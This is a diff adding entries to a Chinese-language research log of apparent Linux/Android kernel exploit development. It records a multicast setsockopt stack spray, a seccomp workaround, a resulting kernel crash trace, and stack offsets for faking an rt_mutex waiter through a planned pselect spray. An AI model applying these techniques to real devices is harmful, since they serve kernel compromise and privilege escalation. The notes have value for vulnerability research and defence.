@@ -6165,3 +6165,36 @@ stage1（不触发链，设备保持 ALIVE）逐轮实测：
 ⇒ 修法（下一轮）：从 /proc/net/dev 里挑一个非 lo 的接口名，再 if_nametoindex；
    若仍为 0，则改用 INADDR_ANY + gf_interface=0（内核按组地址自选设备）
 ```
+
+## A465–A467（round 1146）★★★ MCAST 喷涂首次成功（ret=0），并由此得到判据 A 的真机硬证据
+```
+A465  if_nametoindex() 走 netlink，被 seccomp 拒（EACCES 13）⇒ 一直返回 0
+      探针实测：ioctl(SIOCGIFINDEX,"wlan0") = 9；SIOCGIFFLAGS = 0x1043（含 IFF_MULTICAST）
+      ⇒ 改用 ioctl(SIOCGIFINDEX) + 筛 IFF_UP|IFF_MULTICAST 的接口
+A466  探针（设备实跑，决定性）：
+        wlan0 ifindex=9
+        A: 不 mjoin 直接 msf(ifidx=9)      → 22/22
+        B: 先 mjoin(ip_mreqn idx=9) 再 msf → mjoin r=0, **msf r=0**   ★
+        C: bind 0.0.0.0 但不 mjoin         → 22
+        E: MCAST_JOIN_GROUP(42) 再 msf     → r=0
+      ⇒ 成功三条件：真实 ifindex（非 0/非 lo）+ GROUP 先 join 同一 idx + 同组地址
+A467  用 G12_MCAST_OPT=48（MCAST_MSFILTER）跑 stage1（p23）：
+        marks: … |ifpick=9 gi=9 mr_idx=9|mjoin r=0 errno=0 grp=0100ffef|stamp-done ret=0 rr=0 errno=0|park-forever|
+        ⇒ **喷涂通道打开（历史首次 ret=0）**
+        KP1886: Unable to handle kernel paging request at virtual address 0063bdf1e60293b7
+                pc : _raw_spin_trylock+0x1c/0xa0
+                lr : rt_mutex_adjust_prio_chain+0x10c/0x858
+                sp : ffffff802a483910
+        ⇒ ★判据 A 的真机证据：rt_mutex_adjust_prio_chain 真的执行了，
+          并在拿 waiter->lock 的 wait_lock 时用了垃圾值（说明 waiter->lock 读到的不是我们的 mirror）
+崩因（关键约束）：
+  optname=43(MCAST_BLOCK_SOURCE) 走 group_source_req(260B)，但内核第一关就
+    if (gsr.gsr_source.ss_family != AF_INET) return -EADDRNOTAVAIL;   ⇒ 一直是 -99
+  且 gsr_source@0x88 与 waiter.rb_right@0x88 冲突（必须 0），不可能两全
+  optname=48(MCAST_MSFILTER) 走 group_filter，栈拷贝只有 GROUP_FILTER_SIZE(0)=144B(0x00..0x90)
+    ⇒ waiter 位于 buf+0x80（0x80..0xD0）、mirror 在 0xD8 **全在拷贝范围外**
+    ⇒ 内核读到旧栈垃圾 ⇒ _raw_spin_trylock(垃圾) ⇒ Oops
+⇒ 结论：MCAST 载体可用但只覆盖 0x80..0x90（waiter 前 0x10 字节），不够放 waiter+mirror
+⇒ 下一步（A468）：改用 pselect 载体 —— core_sys_select 的 stack_fds = 栈基+0x3cd8，
+   waiter = 0x3ce0（距 bits 仅 0x08），n=336 ⇒ size=42 ⇒ 三块连续覆盖 0x3cd8..0x3d56(126B)
+   足够放 waiter(0x3ce0..0x3d30) + mirror(0x3d30..0x3d50)，且三块内容全部用户可控
